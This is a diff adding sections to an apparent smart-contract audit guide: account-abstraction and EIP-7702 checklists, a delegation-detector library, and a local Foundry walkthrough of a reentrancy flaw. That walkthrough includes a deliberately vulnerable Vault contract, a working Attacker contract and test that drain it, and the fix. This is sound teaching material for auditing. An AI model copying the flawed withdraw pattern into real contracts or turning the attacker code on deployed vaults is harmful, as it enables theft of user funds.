@@ -520,6 +520,83 @@ Transfer-hook and callback implementations (when the audited contract is the tok
 | Migration contracts | One-shot migration helpers are privileged and short-lived: are they disabled or drained of approvals after use? |
 | Shared library contracts | Library state (the Parity lesson) — libraries with their own state or initialisers get the full T2 treatment |
 
+### T16. Account abstraction: ERC-4337 accounts, paymasters, and EIP-7702 delegation
+
+Account abstraction moves transaction validity from protocol rules
+into audited code, so the account contract itself becomes the
+highest-value target in the system. Two schemes are live and must be
+audited differently; confusing them is itself a finding.
+
+ERC-4337 (UserOperations through a singleton EntryPoint):
+
+| Check | Failure it prevents |
+|---|---|
+| `validateUserOp` is callable only by the EntryPoint, and `execute`-style functions only by the EntryPoint or the account itself | Anyone calling `execute` directly drains the account; this remains the most common critical in smart-account audits |
+| The signature is verified against the EntryPoint-supplied `userOpHash` (which binds chain ID and EntryPoint address), covering call data **and** gas/paymaster fields | Re-deriving a hash from selected fields leaves unsigned fields malleable: a bundler or attacker raises gas limits or swaps the paymaster and the account pays |
+| Signature failure returns the failure value in packed `validationData` instead of reverting, and `validAfter`/`validUntil` are packed in the correct bit positions | Reverting breaks bundler simulation/gas estimation; swapped time fields silently create never-valid or always-valid operations |
+| Validation obeys the ERC-7562 validation rules: no banned opcodes, no storage access outside the account's own (and associated) slots, no dependence on block environment that simulation cannot reproduce | Operations that validate in simulation but fail (or are banned by bundlers) on-chain; paymaster/account griefing of bundler infrastructure |
+| Nonce handling uses the EntryPoint's nonce manager (including parallel nonce keys) rather than a hand-rolled counter that validation and execution can desynchronise | Replay of a signed operation, or permanent account lockout after a failed execution |
+| Factory/`initCode` deployment is deterministic (CREATE2) and the counterfactual address cannot be squatted or initialised by a stranger with attacker-chosen owners | Funds sent to the undeployed account address are captured by whoever deploys it first with their own signer set |
+| Paymaster `validatePaymasterUserOp` bounds sponsorship by policy (sender, target, value, rate) checked in validation, and its EntryPoint deposit/stake cannot be drained by operations that validate but revert in execution | Paymaster drain: the classic sponsored-gas bleed, where validation passes, execution burns gas, and the paymaster pays for attacker-chosen work |
+| Session keys / scoped permissions encode target, selector, value cap, and expiry in the signed data, and revocation actually invalidates outstanding signed operations | A leaked or over-scoped session key becomes a full account key |
+
+EIP-7702 (an EOA delegates to contract code; live since the Pectra
+upgrade, May 2025). A type-`0x04` transaction carries signed
+authorisation tuples `[chain_id, address, nonce, y_parity, r, s]`;
+the EOA's code becomes the 23-byte delegation designator
+`0xef0100 || delegate address`, and calls to the EOA then execute the
+delegate's code in the EOA's own context — its balance, its storage,
+`msg.sender` equal to the EOA. The delegation persists until the EOA
+signs a new authorisation (delegating to the zero address clears it).
+
+| Check | Failure it prevents |
+|---|---|
+| No audited contract treats `tx.origin == msg.sender`, `extcodesize == 0`, or "caller is an EOA" as a security boundary | All three assumptions are false for a delegated EOA, which runs arbitrary code while remaining `tx.origin`; reentrancy/flash-loan guards built on them are bypassed without any bug in the delegate |
+| Delegate contracts are audited as code that will run with **many** EOAs' storage: initialisation is per-account, cannot be front-run on a fresh delegation, and storage layout cannot collide with a previous delegate's leftovers | An attacker initialises a victim's freshly delegated account with attacker owners, or a second delegation inherits poisoned storage from the first |
+| Authorisation handling rejects `chain_id == 0` in wallet/protocol flows unless cross-chain delegation is explicitly intended | A chain-ID-zero authorisation is replayable on every chain supporting 7702 where the nonce matches; one phished signature delegates the EOA everywhere at once |
+| Revocation and re-delegation are tested, including delegating to a contract that itself expects `delegatecall` semantics or immutable state | A delegate that reads its own immutables/storage behaves differently per EOA; a "revoked" account that still carries designator code is not revoked |
+| Protocols that receive calls from EOAs (permit-style flows, claim contracts, allowlists) are re-tested with a delegated caller | Callback/reentrancy behaviour from an address the protocol classified as a plain user |
+
+A complete, minimal delegation detector for fork tests and monitoring
+(the designator prefix is the whole check; anything else is not a
+7702 delegation):
+
+```solidity
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.24;
+
+library DelegationCheck {
+    /// @notice True iff `account` carries an EIP-7702 delegation
+    /// designator (0xef0100 || 20-byte delegate address).
+    function isDelegated(address account) internal view returns (bool) {
+        bytes memory code = account.code;
+        if (code.length != 23) return false;
+        return code[0] == 0xef && code[1] == 0x01 && code[2] == 0x00;
+    }
+
+    /// @notice The delegate address, or address(0) if not delegated.
+    function delegateOf(address account) internal view returns (address) {
+        if (!isDelegated(account)) return address(0);
+        bytes memory code = account.code;
+        address delegate;
+        assembly {
+            // Skip the 3-byte prefix; the next 20 bytes are the address.
+            delegate := shr(96, mload(add(code, 35)))
+        }
+        return delegate;
+    }
+}
+```
+
+Verify the assembly offset before relying on it: `code` points at a
+length word, so byte 0 of the designator is at `code + 32`, and the
+delegate address occupies bytes 3..22, i.e. the top 20 bytes of the
+word loaded at `code + 35` — hence `shr(96, ...)`. Test both
+functions against a delegated EOA, a plain EOA, and a normal contract
+on a fork; a detector that has only seen the happy path is not
+evidence.
+
+
 ## Tooling
 
 > [!TIP]
@@ -657,6 +734,150 @@ Structure every finding as Evidence -> Finding -> Path.
 | Ignoring token quirks because "we only support standard tokens" | Support is defined by what the code accepts, not by the documentation (T9) |
 | Marking centralisation "informational" by default | A single upgrade key is a Critical-grade trust assumption; report it at its real weight |
 
+## Worked walkthrough
+
+A complete local audit of one flaw class — single-function reentrancy
+(SWC-107) — from intake to remediation proof, entirely on a local
+Foundry project. No fork, no live network, no real funds: the
+"victim" and "attacker" are test contracts holding test ether.
+
+**Intake.** Scope is one file, `src/Vault.sol`, at a recorded commit.
+The invariant written before review (Phase 2) is: *no account can
+withdraw more ether than it deposited, in any call sequence.* Manual
+review of the only value-moving function finds the call-before-effect
+shape immediately:
+
+```solidity
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.24;
+
+contract Vault {
+    mapping(address => uint256) public balances;
+
+    function deposit() external payable {
+        balances[msg.sender] += msg.value;
+    }
+
+    function withdraw(uint256 amount) external {
+        require(balances[msg.sender] >= amount, "insufficient");
+        // FLAW: external call hands control to msg.sender while
+        // balances[msg.sender] still shows the pre-withdrawal value.
+        (bool ok, ) = msg.sender.call{value: amount}("");
+        require(ok, "transfer failed");
+        balances[msg.sender] -= amount;
+    }
+}
+```
+
+**Proof of concept.** The attacker contract deposits 1 ether, then
+re-enters `withdraw` from its `receive()` hook while the vault still
+holds funds. The test quantifies impact in balances, per Phase 7 —
+not merely "it did not revert":
+
+```solidity
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.24;
+
+import {Test} from "forge-std/Test.sol";
+import {Vault} from "../src/Vault.sol";
+
+contract Attacker {
+    Vault public vault;
+    constructor(Vault _vault) { vault = _vault; }
+
+    function attack() external payable {
+        vault.deposit{value: msg.value}();
+        vault.withdraw(msg.value);
+    }
+
+    receive() external payable {
+        if (address(vault).balance >= 1 ether) {
+            vault.withdraw(1 ether);
+        }
+    }
+}
+
+contract VaultReentrancyTest is Test {
+    Vault vault;
+    Attacker attacker;
+    address victim = makeAddr("victim");
+
+    function setUp() public {
+        vault = new Vault();
+        attacker = new Attacker(vault);
+        vm.deal(victim, 5 ether);
+        vm.prank(victim);
+        vault.deposit{value: 5 ether}();
+        vm.deal(address(this), 1 ether);
+    }
+
+    function test_reentrancyDrainsVault() public {
+        attacker.attack{value: 1 ether}();
+        // Deposited 1 ether; anything above that is stolen value.
+        assertGt(address(attacker).balance, 1 ether);
+        assertEq(address(vault).balance, 0);
+    }
+}
+```
+
+```bash
+forge build
+forge test --match-test test_reentrancyDrainsVault -vvvv
+# Expected on the flawed code: PASS (the flaw is proven), with the
+# trace showing repeated withdraw() frames nested inside receive().
+```
+
+**Triage cross-check.** Slither is run and its `reentrancy-eth`
+detector hit is recorded as *confirmed by PoC*, not reported on the
+detector's authority alone:
+
+```bash
+slither . --detect reentrancy-eth,reentrancy-no-eth
+```
+
+**Remediation.** Checks-Effects-Interactions: decrement the balance
+before the external call, so a re-entered call sees the true state
+and fails the balance check. A reentrancy guard is defence in depth,
+not a substitute for correct ordering:
+
+```solidity
+    function withdraw(uint256 amount) external {
+        require(balances[msg.sender] >= amount, "insufficient");
+        balances[msg.sender] -= amount;              // effect first
+        (bool ok, ) = msg.sender.call{value: amount}("");  // then interaction
+        require(ok, "transfer failed");
+    }
+```
+
+**Remediation proof.** The same test is re-run against the fixed
+code. It must now fail its drain assertions — the attacker recovers
+exactly its 1 ether and the victim's 5 ether remains — so the test
+is inverted into a regression test asserting the invariant directly:
+
+```solidity
+    function test_fixedVaultPreservesInvariant() public {
+        attacker.attack{value: 1 ether}();
+        assertEq(address(attacker).balance, 1 ether);
+        assertEq(address(vault).balance, 5 ether);
+    }
+```
+
+```bash
+forge test --match-test test_fixedVaultPreservesInvariant -vvvv
+# Expected on the fixed code: PASS. The original drain test now
+# FAILS, which is the remediation evidence; keep both in the report.
+```
+
+**Finding written up.** Title: "Single-function reentrancy in
+`Vault.withdraw` (SWC-107)". Evidence: commit, line range, Slither
+hit, PoC trace, balances before/after (vault 6 ether → 0; attacker
+1 ether in, 6 ether out). Path: deposit → withdraw → `receive()`
+re-entry → repeat until empty. Severity: Critical (direct loss,
+unprivileged), with impact and likelihood stated separately.
+Residual note: the fix is verified for this function; sibling
+functions sharing `balances` must be checked for the cross-function
+variant before the class is closed.
+
 ## Self-check
 
 - [ ] Scope, commit hash, and authorisation are recorded before any active step.
@@ -727,6 +948,26 @@ Contradictions and currency notes:
 | SWC Registry as a live standard | It is a frozen registry (unmaintained since ~2020); used as vocabulary, supplemented by incident literature and the OWASP Smart Contract Top 10 for newer classes |
 
 Cross-source synthesis applied in this skill: the Phase 2 invariant list is deliberately written before manual review (Trail of Bits doctrine) and then used three times — as the manual-review checklist for T10, as the Echidna/Foundry property suite in Phase 6, and as the regression suite for upgrade simulation in Phase 8. No single source prescribes that exact triple use; it is the combination of the building-secure-contracts workflow, the Foundry invariant-testing model, and standard upgrade-review practice.
+
+### Verified primary sources (annotated)
+
+> [!NOTE]
+> Each entry below was checked against the publisher's own page or repository. Use the exact title and URL when citing; a homepage alone is not evidence for a specific claim.
+
+| Source (exact title) | URL | What it proves in this skill |
+|---|---|---|
+| Solidity documentation — Security Considerations | https://docs.soliditylang.org/en/latest/security-considerations.html | Reentrancy, Checks-Effects-Interactions and fail-safe guidance |
+| EIP-712: Typed structured data hashing and signing | https://eips.ethereum.org/EIPS/eip-712 | Domain separation fields audited in T5 |
+| EIP-2612: Permit Extension for EIP-20 Signed Approvals | https://eips.ethereum.org/EIPS/eip-2612 | Permit semantics and fork-replay caveat |
+| EIP-1967: Proxy Storage Slots | https://eips.ethereum.org/EIPS/eip-1967 | Implementation/admin/beacon slot values in T7 |
+| EIP-1822: Universal Upgradeable Proxy Standard (UUPS) | https://eips.ethereum.org/EIPS/eip-1822 | UUPS upgrade location and proxiableUUID check |
+| ERC-4626: Tokenized Vault Standard | https://eips.ethereum.org/EIPS/eip-4626 | Share/asset conversion surface for inflation and rounding review |
+| SWC Registry | https://swcregistry.io/ | SWC-100–SWC-136 vocabulary; frozen registry, supplemented by incident literature |
+| Trail of Bits — Building Secure Contracts | https://github.com/crytic/building-secure-contracts | Property-first workflow, token-integration and upgradeability checklists |
+| Crytic — Slither | https://github.com/crytic/slither | Detector and printer names; triage every hit manually |
+| Foundry Book | https://book.getfoundry.sh/ | forge/cast/anvil, fuzz, invariant and fork-test semantics and cheatcodes |
+| OpenZeppelin Contracts documentation | https://docs.openzeppelin.com/contracts/ | Reference guards, SafeERC20, ECDSA, access control and proxy patterns |
+| Crytic — Echidna | https://github.com/crytic/echidna | Property-based fuzzing model and counterexample discipline |
 
 ---
 *Part of Muse-Red by adip (adiprmx) — the original library at github.com/adiprmx/Muse-Red. © 2026 adip, licensed under the Muse-Red License (MRL) v1.0.*
